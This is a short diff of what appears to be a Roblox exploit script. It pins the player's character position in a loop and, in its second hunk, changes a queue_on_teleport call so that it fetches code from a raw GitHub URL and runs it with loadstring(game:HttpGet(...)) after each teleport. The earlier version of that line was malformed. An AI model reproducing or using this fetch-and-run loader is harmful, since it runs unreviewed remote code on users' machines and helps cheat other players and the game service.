@@ -19,7 +19,7 @@ task.spawn(function()
 	repeat
 		task.wait()
 		
-		game.Players.LocalPlayer.Character.PrimaryPart.CFrame = CFrame.new(defaults + Vector3.new(10, 5, 0))
+		LocalPlayer.Character.PrimaryPart.CFrame = CFrame.new(defaults + Vector3.new(10, 5, 0))
 	until not game
 end)
 
@@ -46,7 +46,7 @@ ReplicatedStorageService.OtherTradeServerData.OnClientEvent:Connect(function(Ser
 		table.insert(AllServerIDs, ServerID)
 	end
 	
-	queue_on_teleport("https://raw.githubusercontent.com/palachpalach20-sketch/tests/refs/heads/main/test8'))()")
+	queue_on_teleport("loadstring(game:HttpGet('https://raw.githubusercontent.com/testdfsdfd/bwds/refs/heads/main/test9'))()")
 
 	repeat
 		task.wait(1)
